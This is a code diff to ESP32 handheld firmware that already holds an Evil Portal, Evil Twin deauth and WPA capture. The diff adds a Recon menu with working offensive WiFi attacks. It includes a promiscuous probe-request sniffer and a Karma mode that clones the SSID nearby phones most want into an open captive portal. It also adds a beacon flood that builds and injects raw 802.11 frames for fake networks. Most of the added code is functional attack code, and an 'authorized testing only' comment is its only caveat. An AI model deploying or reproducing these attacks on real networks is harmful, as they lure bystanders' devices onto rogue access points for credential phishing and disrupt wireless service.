@@ -119,7 +119,8 @@ bool dotOn = false;
 // Two selectable projects share this firmware; the main menu picks one and the
 // device runs either the Evil Portal (ST_RUNNING) or the WiFi Duck
 // (ST_DUCK_RUNNING) -- never both at once.
-enum AppState { ST_MENU_MAIN, ST_MENU_PORTAL, ST_MENU_DUCK, ST_MENU_CONFIG, ST_MENU_SCAN, ST_RUNNING, ST_DUCK_RUNNING, ST_SNIFF };
+enum AppState { ST_MENU_MAIN, ST_MENU_PORTAL, ST_MENU_DUCK, ST_MENU_CONFIG, ST_MENU_SCAN, ST_RUNNING, ST_DUCK_RUNNING, ST_SNIFF,
+                ST_MENU_RECON, ST_PROBE, ST_BEACON, ST_KARMA };
 AppState appState = ST_MENU_MAIN;
 int menuSel = 0;              // highlighted row in the current menu
 
@@ -2767,6 +2768,217 @@ void sendPcap() {
   f.close();
 }
 
+// ======================= Recon (probe sniff / beacon flood / karma) =======================
+// Passive recon + two active toys. Probe Sniffer lists the SSIDs nearby phones
+// are searching for; Karma clones the most-wanted one into an open portal with a
+// tap; Beacon Flood spams a pile of junk SSIDs. Authorized testing only.
+
+#define PROBE_MAX 20
+String   probeSsid[PROBE_MAX];
+uint16_t probeHits[PROBE_MAX];
+int      probeCount = 0;
+
+// Lock-free staging ring filled by the promiscuous callback, merged in loop().
+#define PROBE_Q 24
+struct ProbePkt { char ssid[33]; };
+static ProbePkt     probeQ[PROBE_Q];
+static volatile int probeHead = 0, probeTail = 0;
+
+uint8_t       reconChannel = 1;     // current hop channel
+unsigned long lastHop = 0;
+
+// Probe-request RX callback: pull the requested SSID (first tag) and stage it.
+void probeCb(void *buf, wifi_promiscuous_pkt_type_t type) {
+  (void)type;
+  const wifi_promiscuous_pkt_t *p = (const wifi_promiscuous_pkt_t *)buf;
+  const uint8_t *fr = p->payload;
+  int len = p->rx_ctrl.sig_len;
+  if (len < 26) return;
+  uint8_t fc0 = fr[0];
+  if (((fc0 >> 2) & 3) != 0 || ((fc0 >> 4) & 0xF) != 4) return;  // not a probe request
+  int tp = 24;                          // tagged params start right after the header
+  if (fr[tp] != 0) return;              // first element must be the SSID (id 0)
+  int sl = fr[tp + 1];
+  if (sl < 1 || sl > 32 || tp + 2 + sl > len) return;  // skip wildcard / malformed
+  int next = (probeHead + 1) % PROBE_Q;
+  if (next == probeTail) return;        // ring full
+  memcpy(probeQ[probeHead].ssid, fr + tp + 2, sl);
+  probeQ[probeHead].ssid[sl] = 0;
+  probeHead = next;
+}
+
+// Merge staged probes into the deduped list (called from loop). Returns true if
+// the list changed (so the screen is only repainted when needed).
+bool probeDrain() {
+  bool changed = false;
+  while (probeTail != probeHead) {
+    String s = String(probeQ[probeTail].ssid);
+    probeTail = (probeTail + 1) % PROBE_Q;
+    int f = -1;
+    for (int i = 0; i < probeCount; i++) if (probeSsid[i] == s) { f = i; break; }
+    if (f >= 0) { probeHits[f]++; changed = true; }
+    else if (probeCount < PROBE_MAX) { probeSsid[probeCount] = s; probeHits[probeCount] = 1; probeCount++; changed = true; }
+  }
+  return changed;
+}
+
+// Index of the most-requested SSID (for Karma's one-tap clone).
+int probeTopIdx() {
+  int best = -1;
+  for (int i = 0; i < probeCount; i++) if (best < 0 || probeHits[i] > probeHits[best]) best = i;
+  return best;
+}
+
+void drawProbeScreen(bool karma) {
+  fillBgBand(0, 135);
+  fillVGrad(0, 0, 240, 26, C_HDR_TOP, C_HDR_BOT);
+  M5.Lcd.setTextDatum(ML_DATUM);
+  M5.Lcd.setTextSize(2);
+  M5.Lcd.setTextColor(TFT_WHITE);
+  M5.Lcd.drawString(karma ? "KARMA" : "PROBES", 8, 13);
+  drawBatteryAt(206, 6, TFT_WHITE, C_HDR_TOP);
+
+  const int rows = 6, y0 = 32, rowH = 15;
+  if (probeCount == 0) {
+    M5.Lcd.setTextSize(1);
+    M5.Lcd.setTextColor(C_MUTED, C_BG);
+    M5.Lcd.drawString("Listening for probe requests...", 10, 42);
+  }
+  int top = probeTopIdx();
+  for (int r = 0; r < rows && r < probeCount; r++) {
+    int y = y0 + r * rowH;
+    M5.Lcd.setTextSize(1);
+    String s = probeSsid[r]; if (s.length() > 24) s = s.substring(0, 23) + "~";
+    M5.Lcd.setTextDatum(ML_DATUM);
+    M5.Lcd.setTextColor((r == top) ? C_ACCENT2 : C_MUTED, C_BG);
+    M5.Lcd.drawString(s, 10, y + 6);
+    M5.Lcd.setTextDatum(MR_DATUM);
+    M5.Lcd.setTextColor(C_MUTED, C_BG);
+    M5.Lcd.drawString("x" + String(probeHits[r]), 232, y + 6);
+  }
+
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED);
+  M5.Lcd.setTextDatum(BL_DATUM);
+  M5.Lcd.drawString(karma ? "A:clone top  holdB:back" : "holdB:back", 6, 134);
+  M5.Lcd.setTextDatum(BR_DATUM);
+  M5.Lcd.drawString("ch" + String((int)reconChannel) + "  " + String(probeCount), 234, 134);
+  drawBloodFrame();
+}
+
+// Shared start for the promiscuous probe recon (Probe Sniffer + Karma).
+void startProbeRecon(AppState st) {
+  probeCount = 0; probeHead = probeTail = 0;
+  WiFi.mode(WIFI_STA);
+  WiFi.disconnect(false);
+  delay(50);
+  esp_wifi_set_promiscuous(true);
+  wifi_promiscuous_filter_t filt;
+  filt.filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT;
+  esp_wifi_set_promiscuous_filter(&filt);
+  esp_wifi_set_promiscuous_rx_cb(&probeCb);
+  reconChannel = 1;
+  esp_wifi_set_channel(reconChannel, WIFI_SECOND_CHAN_NONE);
+  appState = st;
+  lastTick = millis(); lastHop = millis();
+  drawProbeScreen(st == ST_KARMA);
+}
+void startProbeSniffer() { startProbeRecon(ST_PROBE); }
+void startKarma()        { startProbeRecon(ST_KARMA); }
+
+void stopProbeRecon() {
+  esp_wifi_set_promiscuous(false);
+  WiFi.mode(WIFI_OFF);
+}
+
+// Clone the given SSID into an open captive portal (reuses the whole portal
+// stack). cfgSsid is set in RAM only (not persisted), so the AP + dashboard show
+// the cloned name; a reboot or a /settings change restores the configured one.
+void karmaClone(const String &ssid) {
+  stopProbeRecon();
+  cfgSsid = ssid;
+  startPortal();        // -> ST_RUNNING, open AP named `ssid` + captive portal
+}
+
+// ---- Beacon flood ----
+static const char* BEACON_LIST[] = {
+  "FBI Surveillance Van", "Free Public WiFi", "Pretty Fly for a WiFi",
+  "Virus.exe", "Mom Use This One", "Hack Me If You Can", "Loading...",
+  "NSA Listening Post", "Area 51", "It Hurts When IP", "Drop It Like Its Hotspot",
+  "Nacho WiFi", "Winternet Is Coming", "The LAN Before Time"
+};
+#define BEACON_N ((int)(sizeof(BEACON_LIST) / sizeof(BEACON_LIST[0])))
+unsigned long beaconSent = 0;
+unsigned long lastBeacon = 0;
+static uint8_t beaconBuf[128];
+
+// Assemble a minimal 802.11 beacon for `ssid` on `ch` sourced from `bssid`.
+int buildBeacon(const char *ssid, uint8_t ch, const uint8_t *bssid) {
+  int n = 0;
+  beaconBuf[n++] = 0x80; beaconBuf[n++] = 0x00;            // beacon
+  beaconBuf[n++] = 0x00; beaconBuf[n++] = 0x00;            // duration
+  for (int i = 0; i < 6; i++) beaconBuf[n++] = 0xFF;       // dst = broadcast
+  for (int i = 0; i < 6; i++) beaconBuf[n++] = bssid[i];   // src
+  for (int i = 0; i < 6; i++) beaconBuf[n++] = bssid[i];   // bssid
+  beaconBuf[n++] = 0x00; beaconBuf[n++] = 0x00;            // seq
+  for (int i = 0; i < 8; i++) beaconBuf[n++] = 0x00;       // timestamp
+  beaconBuf[n++] = 0x64; beaconBuf[n++] = 0x00;            // beacon interval
+  beaconBuf[n++] = 0x01; beaconBuf[n++] = 0x04;            // capabilities (ESS)
+  int sl = strlen(ssid); if (sl > 32) sl = 32;
+  beaconBuf[n++] = 0x00; beaconBuf[n++] = (uint8_t)sl;     // SSID element
+  memcpy(beaconBuf + n, ssid, sl); n += sl;
+  beaconBuf[n++] = 0x01; beaconBuf[n++] = 0x08;            // supported rates
+  beaconBuf[n++] = 0x82; beaconBuf[n++] = 0x84; beaconBuf[n++] = 0x8b; beaconBuf[n++] = 0x96;
+  beaconBuf[n++] = 0x24; beaconBuf[n++] = 0x30; beaconBuf[n++] = 0x48; beaconBuf[n++] = 0x6c;
+  beaconBuf[n++] = 0x03; beaconBuf[n++] = 0x01; beaconBuf[n++] = ch;   // DS param (channel)
+  return n;
+}
+
+void drawBeaconScreen() {
+  fillBgBand(0, 135);
+  fillVGrad(0, 0, 240, 26, C_HDR_TOP, C_HDR_BOT);
+  M5.Lcd.setTextDatum(MC_DATUM);
+  M5.Lcd.setTextSize(2);
+  M5.Lcd.setTextColor(TFT_WHITE);
+  M5.Lcd.drawString("BEACON FLOOD", 112, 13);
+  drawBatteryAt(206, 6, TFT_WHITE, C_HDR_TOP);
+
+  M5.Lcd.setTextDatum(TL_DATUM);
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED, C_BG);
+  M5.Lcd.drawString(String(BEACON_N) + " fake SSIDs flooding ch" + String((int)reconChannel), 8, 34);
+  M5.Lcd.drawString("Phones nearby see a crowd of", 8, 48);
+  M5.Lcd.drawString("junk networks.", 8, 60);
+
+  M5.Lcd.fillRoundRect(8, 78, 224, 34, 8, C_CARD);
+  M5.Lcd.setTextColor(C_MUTED, C_CARD);
+  M5.Lcd.drawString("BEACONS SENT", 16, 84);
+  M5.Lcd.setTextSize(3);
+  M5.Lcd.setTextColor(C_COUNT, C_CARD);
+  M5.Lcd.drawString(String(beaconSent), 16, 93);
+
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED);
+  M5.Lcd.setTextDatum(BL_DATUM);
+  M5.Lcd.drawString("holdB:back", 6, 134);
+  drawBloodFrame();
+}
+
+void startBeaconFlood() {
+  WiFi.mode(WIFI_AP);
+  WiFi.softAP("portal-evil");            // bring the AP interface up for injection
+  reconChannel = 1;
+  esp_wifi_set_channel(reconChannel, WIFI_SECOND_CHAN_NONE);
+  beaconSent = 0; lastBeacon = 0;
+  appState = ST_BEACON;
+  lastTick = millis(); lastHop = millis();
+  drawBeaconScreen();
+}
+void stopBeaconFlood() {
+  WiFi.softAPdisconnect(true);
+  WiFi.mode(WIFI_OFF);
+}
+
 // Clone the chosen AP (open, same SSID + channel) and start deauthing it.
 void startTwin(int idx) {
   twinSSID = scanSsid[idx];
@@ -2948,10 +3160,28 @@ void toastMsg(const char* msg) {
 }
 
 int currentMenuCount() {
-  if (appState == ST_MENU_MAIN)   return 4;  // Evil Portal / WiFi Duck / Config / Exit
+  if (appState == ST_MENU_MAIN)   return 5;  // Evil Portal / WiFi Duck / Recon / Config / Exit
   if (appState == ST_MENU_PORTAL) return 6;  // Start / Evil Twin / Capture WPA / Info / Reset / Back
   if (appState == ST_MENU_DUCK)   return 3;  // Start Duck / Info / Back
+  if (appState == ST_MENU_RECON)  return 4;  // Probe Sniffer / Beacon Flood / Karma / Back
   return 5;                                  // Beep / LED / Brightness / Flip / Back
+}
+
+// First visible row when a menu is longer than the screen (menus scroll like the
+// target picker). menuEnsureVisible keeps the current selection on screen.
+int menuTop = 0;
+int menuVisible() {
+  int vis = (appState == ST_MENU_MAIN) ? 4 : 5;   // rows that fit above the footer
+  int n = currentMenuCount();
+  return n < vis ? n : vis;
+}
+void menuEnsureVisible() {
+  int vis = menuVisible();
+  int n = currentMenuCount();
+  if (menuSel < menuTop)            menuTop = menuSel;
+  if (menuSel >= menuTop + vis)     menuTop = menuSel - vis + 1;
+  if (menuTop > n - vis)            menuTop = n - vis;
+  if (menuTop < 0)                  menuTop = 0;
 }
 
 // Row geometry for the current menu state.
@@ -2963,8 +3193,12 @@ void menuGeom(int &y0, int &rowH, int &rowInner) {
 // Label + icon for row i of the current menu.
 void menuItem(int i, String &label, int &icon) {
   if (appState == ST_MENU_MAIN) {
-    const char* L[] = {"Evil Portal", "WiFi Duck", "Configuration", "Exit"};
-    const int   I[] = {IC_TOOLS, IC_DUCK, IC_CONFIG, IC_POWER};
+    const char* L[] = {"Evil Portal", "WiFi Duck", "Recon", "Configuration", "Exit"};
+    const int   I[] = {IC_TOOLS, IC_DUCK, IC_TWIN, IC_CONFIG, IC_POWER};
+    label = L[i]; icon = I[i];
+  } else if (appState == ST_MENU_RECON) {
+    const char* L[] = {"Probe Sniffer", "Beacon Flood", "Karma", "Back"};
+    const int   I[] = {IC_TWIN, IC_TWIN, IC_KEY, IC_BACK};
     label = L[i]; icon = I[i];
   } else if (appState == ST_MENU_PORTAL) {
     const char* L[] = {"Start Portal", "Evil Twin", "Capture WPA", "Device Info", "Reset Captures", "Back"};
@@ -2990,7 +3224,9 @@ void menuItem(int i, String &label, int &icon) {
 // horizontally for the entrance animation.
 void drawMenuRow(int i, bool sel, int xoff) {
   int y0, rowH, rowInner; menuGeom(y0, rowH, rowInner);
-  int y  = y0 + i * rowH;
+  int slot = i - menuTop;
+  if (slot < 0 || slot >= menuVisible()) return;    // outside the scroll window
+  int y  = y0 + slot * rowH;
   int x  = 8 + xoff;
   int yc = y + rowInner / 2;
   String label; int icon; menuItem(i, label, icon);
@@ -3039,14 +3275,18 @@ void updateMenuCounter(int n) {
 // Entrance animation: the rows slide in from the right, staggered, with an
 // ease-out so they settle smoothly into place.
 void animateMenuIn(int n) {
+  (void)n;
+  menuEnsureVisible();
+  int vis = menuVisible();
   int y0, rowH, rowInner; menuGeom(y0, rowH, rowInner);
-  int bandY = y0, bandH = n * rowH + 4;
+  int bandY = y0, bandH = vis * rowH + 4;
   const int STEPS = 8;
   for (int f = 1; f <= STEPS; f++) {
     fillBgBand(bandY, bandH);
-    for (int i = 0; i < n; i++) {
-      float denom = (float)STEPS - i * 0.7f;
-      float p = (denom > 0.5f) ? (f - i * 0.7f) / denom : 1.0f;
+    for (int s = 0; s < vis; s++) {               // stagger by on-screen slot
+      int i = menuTop + s;
+      float denom = (float)STEPS - s * 0.7f;
+      float p = (denom > 0.5f) ? (f - s * 0.7f) / denom : 1.0f;
       if (p <= 0) continue;
       if (p > 1) p = 1;
       float e = 1 - (1 - p) * (1 - p) * (1 - p);   // easeOutCubic
@@ -3056,7 +3296,7 @@ void animateMenuIn(int n) {
     delay(16);
   }
   fillBgBand(bandY, bandH);
-  for (int i = 0; i < n; i++) drawMenuRow(i, i == menuSel, 0);
+  for (int s = 0; s < vis; s++) { int i = menuTop + s; drawMenuRow(i, i == menuSel, 0); }
 }
 
 // Repaint the whole menu screen for the current state + selection. When
@@ -3073,12 +3313,14 @@ void drawMenu(bool animate) {
   M5.Lcd.setTextColor(TFT_WHITE);
   const char* title = (appState == ST_MENU_MAIN)   ? "MAIN MENU"
                      : (appState == ST_MENU_PORTAL) ? "EVIL PORTAL"
-                     : (appState == ST_MENU_DUCK)   ? "WIFI DUCK" : "CONFIG";
+                     : (appState == ST_MENU_DUCK)   ? "WIFI DUCK"
+                     : (appState == ST_MENU_RECON)  ? "RECON" : "CONFIG";
   M5.Lcd.drawString(title, 28, 13);
   drawBatteryAt(206, 6, TFT_WHITE, C_HDR_TOP);
 
+  menuEnsureVisible();
   if (animate) animateMenuIn(n);
-  else for (int i = 0; i < n; i++) drawMenuRow(i, i == menuSel, 0);
+  else { int vis = menuVisible(); for (int s = 0; s < vis; s++) { int i = menuTop + s; drawMenuRow(i, i == menuSel, 0); } }
 
   drawMenuFooter(n);
   if (animate) animateBloodFrame();   // blood runs down the margins as the menu opens
@@ -3090,10 +3332,19 @@ void drawMenu(bool animate) {
 void moveSelection(int oldSel) {
   sfxMove();
   int n = currentMenuCount();
+  int prevTop = menuTop;
+  menuEnsureVisible();
   int y0, rowH, rowInner; menuGeom(y0, rowH, rowInner);
+  if (menuTop != prevTop) {                 // the list scrolled: repaint the window
+    int vis = menuVisible();
+    fillBgBand(y0, vis * rowH + 4);
+    for (int s = 0; s < vis; s++) { int i = menuTop + s; drawMenuRow(i, i == menuSel, 0); }
+    updateMenuCounter(n);
+    return;
+  }
   drawMenuRow(oldSel, false, 0);
   drawMenuRow(menuSel, true, 0);
-  int y = y0 + menuSel * rowH;
+  int y = y0 + (menuSel - menuTop) * rowH;
   M5.Lcd.drawRoundRect(8, y, 224, rowInner, 5, TFT_WHITE);   // flash
   delay(45);
   drawMenuRow(menuSel, true, 0);                             // settle (covers flash)
@@ -3103,7 +3354,7 @@ void moveSelection(int oldSel) {
 // Subtle breathing glow on the highlighted row, toggled on the idle menu tick.
 void pulseSelection() {
   int y0, rowH, rowInner; menuGeom(y0, rowH, rowInner);
-  int y = y0 + menuSel * rowH;
+  int y = y0 + (menuSel - menuTop) * rowH;
   static bool on = false; on = !on;
   M5.Lcd.drawRoundRect(8, y, 224, rowInner, 5, on ? C_BLOOD_HI : C_ACC_HI);
 }
@@ -3171,7 +3422,7 @@ void doExit() {
     }
     if (M5.BtnB.wasPressed()) {
       appState = ST_MENU_MAIN;
-      menuSel = 3;             // "Exit" is row 3 in the main menu
+      menuSel = 4;             // "Exit" is the last row in the main menu
       drawMenu(true);
       return;
     }
@@ -3205,8 +3456,14 @@ void selectCurrent() {
   if (appState == ST_MENU_MAIN) {
     if (menuSel == 0)      { appState = ST_MENU_PORTAL; menuSel = 0; drawMenu(true); }
     else if (menuSel == 1) { appState = ST_MENU_DUCK;   menuSel = 0; drawMenu(true); }
-    else if (menuSel == 2) { appState = ST_MENU_CONFIG; menuSel = 0; drawMenu(true); }
+    else if (menuSel == 2) { appState = ST_MENU_RECON;  menuSel = 0; drawMenu(true); }
+    else if (menuSel == 3) { appState = ST_MENU_CONFIG; menuSel = 0; drawMenu(true); }
     else                   { doExit(); }
+  } else if (appState == ST_MENU_RECON) {
+    if (menuSel == 0)      { startProbeSniffer(); }        // passive probe-request recon
+    else if (menuSel == 1) { startBeaconFlood(); }         // spam SSIDs
+    else if (menuSel == 2) { startKarma(); }               // auto-clone a probed SSID
+    else                   { appState = ST_MENU_MAIN; menuSel = 2; drawMenu(true); }
   } else if (appState == ST_MENU_PORTAL) {
     if (menuSel == 0)      { startPortal(); }               // -> ST_RUNNING (plain open AP)
     else if (menuSel == 1) { enterScan(SCAN_TWIN); }        // Evil Twin -> scan + pick target
@@ -3223,7 +3480,7 @@ void selectCurrent() {
     else if (menuSel == 1) { ledBlinkOn = !ledBlinkOn; saveSettings(); drawMenuRow(menuSel, true, 0); }
     else if (menuSel == 2) { brightLevel = (brightLevel + 1) % 3; applyBrightness(); saveSettings(); drawMenuRow(menuSel, true, 0); }
     else if (menuSel == 3) { flipScreen(); }
-    else                   { appState = ST_MENU_MAIN; menuSel = 2; drawMenu(true); }
+    else                   { appState = ST_MENU_MAIN; menuSel = 3; drawMenu(true); }
   }
 }
 
@@ -3240,6 +3497,7 @@ void handleMenuButtons() {
       sfxBack();
       if      (appState == ST_MENU_PORTAL) { appState = ST_MENU_MAIN; menuSel = 0; drawMenu(true); }
       else if (appState == ST_MENU_DUCK)   { appState = ST_MENU_MAIN; menuSel = 1; drawMenu(true); }
+      else if (appState == ST_MENU_RECON)  { appState = ST_MENU_MAIN; menuSel = 2; drawMenu(true); }
       else if (appState == ST_MENU_CONFIG) { appState = ST_MENU_MAIN; menuSel = 3; drawMenu(true); }
     }
     return;                                      // main menu has no parent
@@ -3401,7 +3659,59 @@ void loop() {
     return;
   }
 
-  // Menu states (ST_MENU_MAIN / ST_MENU_PORTAL / ST_MENU_DUCK / ST_MENU_CONFIG)
+  if (appState == ST_PROBE || appState == ST_KARMA) {
+    bool karma = (appState == ST_KARMA);
+    if (M5.BtnB.pressedFor(800)) {
+      stopProbeRecon();
+      appState = ST_MENU_RECON; menuSel = karma ? 2 : 0; drawMenu(true);
+      return;
+    }
+    if (karma && M5.BtnA.wasPressed()) {       // clone the most-wanted SSID
+      int t = probeTopIdx();
+      if (t >= 0) { karmaClone(probeSsid[t]); return; }   // -> ST_RUNNING
+    }
+    if ((millis() - lastHop) > 280) {          // hop channels to catch more probes
+      lastHop = millis();
+      reconChannel = (reconChannel % 13) + 1;
+      esp_wifi_set_channel(reconChannel, WIFI_SECOND_CHAN_NONE);
+    }
+    bool changed = probeDrain();
+    if (changed || (millis() - lastTick) > 1000) {
+      lastTick = millis();
+      drawProbeScreen(karma);
+    }
+    return;
+  }
+
+  if (appState == ST_BEACON) {
+    if (M5.BtnB.pressedFor(800)) {
+      stopBeaconFlood();
+      appState = ST_MENU_RECON; menuSel = 1; drawMenu(true);
+      return;
+    }
+    if ((millis() - lastBeacon) >= 100) {      // pace the flood (~10 passes/s)
+      lastBeacon = millis();
+      for (int i = 0; i < BEACON_N; i++) {
+        uint8_t bssid[6] = { 0x02, (uint8_t)random(256), (uint8_t)random(256),
+                             (uint8_t)random(256), (uint8_t)random(256), (uint8_t)i };
+        int ln = buildBeacon(BEACON_LIST[i], reconChannel, bssid);
+        esp_wifi_80211_tx(WIFI_IF_AP, beaconBuf, ln, false);
+        beaconSent++;
+      }
+    }
+    if ((millis() - lastHop) > 200) {          // rotate channel
+      lastHop = millis();
+      reconChannel = (reconChannel % 11) + 1;
+      esp_wifi_set_channel(reconChannel, WIFI_SECOND_CHAN_NONE);
+    }
+    if ((millis() - lastTick) > 400) {
+      lastTick = millis();
+      drawBeaconScreen();
+    }
+    return;
+  }
+
+  // Menu states (ST_MENU_MAIN / ST_MENU_PORTAL / ST_MENU_DUCK / ST_MENU_RECON / ST_MENU_CONFIG)
   handleMenuButtons();
 
   // Keep the header battery live without a full repaint. Guarded so it doesn't
